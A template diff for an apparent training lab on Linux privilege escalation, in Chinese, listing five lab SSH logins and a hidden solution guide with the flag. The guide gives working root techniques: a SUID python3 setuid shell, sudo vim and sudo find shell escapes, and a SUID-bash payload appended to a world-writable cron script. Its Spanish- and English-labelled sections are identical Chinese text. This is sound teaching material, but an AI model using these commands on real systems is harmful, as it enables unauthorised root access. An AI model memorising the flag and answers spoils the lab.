@@ -1,0 +1,236 @@
+{% extends "base.html" %}
+{% block title %}权限提升 – HackLabs{% endblock %}
+{% block content %}
+<div class="p-6 max-w-3xl mx-auto">
+  {% include '_lab_header.html' %}
+
+  <!-- 信息横幅 西班牙语 -->
+  <div class="lang-content" data-lang="es">
+    <div class="flex items-start gap-3 p-4 rounded-xl mb-6 text-sm"
+         style="background:rgba(var(--hl-primary-rgb),.08);border:1px solid rgba(var(--hl-primary-rgb),.2)">
+      <i class="ph ph-info text-lg flex-shrink-0 mt-0.5" style="color:var(--hl-primary)"></i>
+      <div>
+        <p class="font-semibold mb-1" style="color:var(--hl-primary)">本实验如何运作？</p>
+        <p class="text-gray-600 dark:text-gray-400">
+          使用系统中任意5个用户通过 SSH 连接。每个用户都有不同的权限提升途径。目标是获取 <strong>root</strong> 权限并读取
+          <code class="font-mono text-xs px-1 py-0.5 rounded" style="background:rgba(0,0,0,.2)">/root/root.txt</code>。
+        </p>
+        <p class="mt-2 text-gray-500 dark:text-gray-500 text-xs">
+          用户 <strong>admin</strong> 拥有完整的 <code class="font-mono">sudo</code> 权限 — 可用于检查机器：SUID 程序、sudoers 配置、定时任务...
+        </p>
+      </div>
+    </div>
+    <div class="hl-card mb-6">
+      <div class="text-xs font-semibold uppercase tracking-wider mb-3" style="color:var(--hl-primary)">
+        <i class="ph ph-terminal-window mr-1"></i> SSH 连接
+      </div>
+      <div class="hl-code text-xs space-y-1">
+        <div class="text-gray-400"># SSH 连接 — 将 {{ target_ip }} 替换为实验 IP</div>
+        <div>ssh admin@{{ target_ip }}      <span class="text-gray-500"># 密码：password1（完整 sudo）</span></div>
+        <div>ssh alice@{{ target_ip }}      <span class="text-gray-500"># 密码：Password1</span></div>
+        <div>ssh bob@{{ target_ip }}        <span class="text-gray-500"># 密码：welcome1</span></div>
+        <div>ssh charlie@{{ target_ip }}    <span class="text-gray-500"># 密码：changeme</span></div>
+        <div>ssh dave@{{ target_ip }}       <span class="text-gray-500"># 密码：P@ssw0rd</span></div>
+      </div>
+    </div>
+  </div>
+
+  <!-- 信息横幅 英语 -->
+  <div class="lang-content" data-lang="en" style="display:none">
+    <div class="flex items-start gap-3 p-4 rounded-xl mb-6 text-sm"
+         style="background:rgba(var(--hl-primary-rgb),.08);border:1px solid rgba(var(--hl-primary-rgb),.2)">
+      <i class="ph ph-info text-lg flex-shrink-0 mt-0.5" style="color:var(--hl-primary)"></i>
+      <div>
+        <p class="font-semibold mb-1" style="color:var(--hl-primary)">本实验如何运作？</p>
+        <p class="text-gray-600 dark:text-gray-400">
+          使用系统中任意5个用户通过 SSH 连接。每个用户都有不同的权限提升途径。目标是获取 <strong>root</strong> 权限并读取
+          <code class="font-mono text-xs px-1 py-0.5 rounded" style="background:rgba(0,0,0,.2)">/root/root.txt</code>。
+        </p>
+        <p class="mt-2 text-gray-500 dark:text-gray-500 text-xs">
+          用户 <strong>admin</strong> 拥有完整的 <code class="font-mono">sudo</code> 权限 — 可用于检查机器：SUID 程序、sudoers 配置、定时任务...
+        </p>
+      </div>
+    </div>
+    <div class="hl-card mb-6">
+      <div class="text-xs font-semibold uppercase tracking-wider mb-3" style="color:var(--hl-primary)">
+        <i class="ph ph-terminal-window mr-1"></i> SSH 连接
+      </div>
+      <div class="hl-code text-xs space-y-1">
+        <div class="text-gray-400"># SSH 连接 — 将 {{ target_ip }} 替换为实验 IP</div>
+        <div>ssh admin@{{ target_ip }}      <span class="text-gray-500"># 密码：password1（完整 sudo）</span></div>
+        <div>ssh alice@{{ target_ip }}      <span class="text-gray-500"># 密码：Password1</span></div>
+        <div>ssh bob@{{ target_ip }}        <span class="text-gray-500"># 密码：welcome1</span></div>
+        <div>ssh charlie@{{ target_ip }}    <span class="text-gray-500"># 密码：changeme</span></div>
+        <div>ssh dave@{{ target_ip }}       <span class="text-gray-500"># 密码：P@ssw0rd</span></div>
+      </div>
+    </div>
+  </div>
+
+</div>
+
+
+
+<div id="resolution-data" class="hidden">
+  <div class="lang-content" data-lang="es">
+    <h3>完整指南 — 通过 SSH 进行权限提升</h3>
+    <p>使用每个用户连接并遵循其特定途径。目标是读取 <code>/root/root.txt</code>。</p>
+
+    <h3>🔑 admin — 完整 sudo</h3>
+    <pre><code class="language-bash">ssh admin@TARGET_IP   # 密码：password1
+sudo su
+cat /root/root.txt
+# 🚩 HL{r00t_pr1v3sc_succ3ss}
+
+# 系统信息收集：
+sudo cat /etc/sudoers.d/*
+find / -perm -4000 -type f 2>/dev/null
+cat /etc/cron.d/*
+ls -la /opt/scripts/</code></pre>
+
+    <h3>🐍 alice — SUID python3</h3>
+    <pre><code class="language-bash">ssh alice@TARGET_IP   # 密码：Password1
+
+# 查找 SUID 程序
+find / -perm -4000 -type f 2>/dev/null
+# → /usr/bin/python3
+
+# 权限提升
+python3 -c 'import os; os.setuid(0); os.system("/bin/bash")'
+id      # uid=0(root)
+cat /root/root.txt
+# 🚩 HL{r00t_pr1v3sc_succ3ss}</code></pre>
+
+    <h3>📝 bob — sudo vim（GTFOBins）</h3>
+    <pre><code class="language-bash">ssh bob@TARGET_IP   # 密码：welcome1
+
+# 查看 sudo 权限
+sudo -l
+# → (ALL) NOPASSWD: /usr/bin/vim
+
+# 权限提升
+sudo vim -c ':!/bin/bash'
+id      # uid=0(root)
+cat /root/root.txt
+# 🚩 HL{r00t_pr1v3sc_succ3ss}</code></pre>
+
+    <h3>⏱ charlie — 可全局写入的定时脚本</h3>
+    <pre><code class="language-bash">ssh charlie@TARGET_IP   # 密码：changeme
+
+# 查看提示
+cat ~/note.txt
+# → 提示：检查系统上自动运行的任务...
+
+# 查找定时任务
+cat /etc/cron.d/*
+# → * * * * * root /opt/scripts/cleanup.sh
+
+# 检查权限
+ls -la /opt/scripts/cleanup.sh
+# → -rwxrwxrwx   （可全局写入！）
+
+# 注入 payload
+echo 'cp /bin/bash /tmp/rootbash; chmod +s /tmp/rootbash' >> /opt/scripts/cleanup.sh
+
+# 等待约1分钟，然后提权
+/tmp/rootbash -p
+id      # euid=0(root)
+cat /root/root.txt
+# 🚩 HL{r00t_pr1v3sc_succ3ss}</code></pre>
+
+    <h3>🔍 dave — sudo find（GTFOBins）</h3>
+    <pre><code class="language-bash">ssh dave@TARGET_IP   # 密码：P@ssw0rd
+
+# 查看 sudo 权限
+sudo -l
+# → (ALL) NOPASSWD: /usr/bin/find
+
+# 权限提升
+sudo find . -exec /bin/bash \; -quit
+id      # uid=0(root)
+cat /root/root.txt
+# 🚩 HL{r00t_pr1v3sc_succ3ss}</code></pre>
+
+  </div>
+  <div class="lang-content" data-lang="en">
+    <h3>完整指南 — 通过 SSH 进行权限提升</h3>
+    <p>使用每个用户连接并遵循其特定途径。目标是读取 <code>/root/root.txt</code>。</p>
+
+    <h3>🔑 admin — 完整 sudo</h3>
+    <pre><code class="language-bash">ssh admin@TARGET_IP   # 密码：password1
+sudo su
+cat /root/root.txt
+# 🚩 HL{r00t_pr1v3sc_succ3ss}
+
+# 系统信息收集：
+sudo cat /etc/sudoers.d/*
+find / -perm -4000 -type f 2>/dev/null
+cat /etc/cron.d/*
+ls -la /opt/scripts/</code></pre>
+
+    <h3>🐍 alice — SUID python3</h3>
+    <pre><code class="language-bash">ssh alice@TARGET_IP   # 密码：Password1
+
+# 查找 SUID 程序
+find / -perm -4000 -type f 2>/dev/null
+# → /usr/bin/python3
+
+# 权限提升
+python3 -c 'import os; os.setuid(0); os.system("/bin/bash")'
+id      # uid=0(root)
+cat /root/root.txt
+# 🚩 HL{r00t_pr1v3sc_succ3ss}</code></pre>
+
+    <h3>📝 bob — sudo vim（GTFOBins）</h3>
+    <pre><code class="language-bash">ssh bob@TARGET_IP   # 密码：welcome1
+
+# 查看 sudo 权限
+sudo -l
+# → (ALL) NOPASSWD: /usr/bin/vim
+
+# 权限提升
+sudo vim -c ':!/bin/bash'
+id      # uid=0(root)
+cat /root/root.txt
+# 🚩 HL{r00t_pr1v3sc_succ3ss}</code></pre>
+
+    <h3>⏱ charlie — 可全局写入的定时脚本</h3>
+    <pre><code class="language-bash">ssh charlie@TARGET_IP   # 密码：changeme
+
+# 查看提示
+cat ~/note.txt
+# → 提示：检查系统上自动运行的任务...
+
+# 查找定时任务
+cat /etc/cron.d/*
+# → * * * * * root /opt/scripts/cleanup.sh
+
+# 检查权限
+ls -la /opt/scripts/cleanup.sh
+# → -rwxrwxrwx   （可全局写入！）
+
+# 注入 payload
+echo 'cp /bin/bash /tmp/rootbash; chmod +s /tmp/rootbash' >> /opt/scripts/cleanup.sh
+
+# 等待约1分钟，然后提权
+/tmp/rootbash -p
+id      # euid=0(root)
+cat /root/root.txt
+# 🚩 HL{r00t_pr1v3sc_succ3ss}</code></pre>
+
+    <h3>🔍 dave — sudo find（GTFOBins）</h3>
+    <pre><code class="language-bash">ssh dave@TARGET_IP   # 密码：P@ssw0rd
+
+# 查看 sudo 权限
+sudo -l
+# → (ALL) NOPASSWD: /usr/bin/find
+
+# 权限提升
+sudo find . -exec /bin/bash \; -quit
+id      # uid=0(root)
+cat /root/root.txt
+# 🚩 HL{r00t_pr1v3sc_succ3ss}</code></pre>
+
+  </div>
+</div>
+
+{% endblock %}
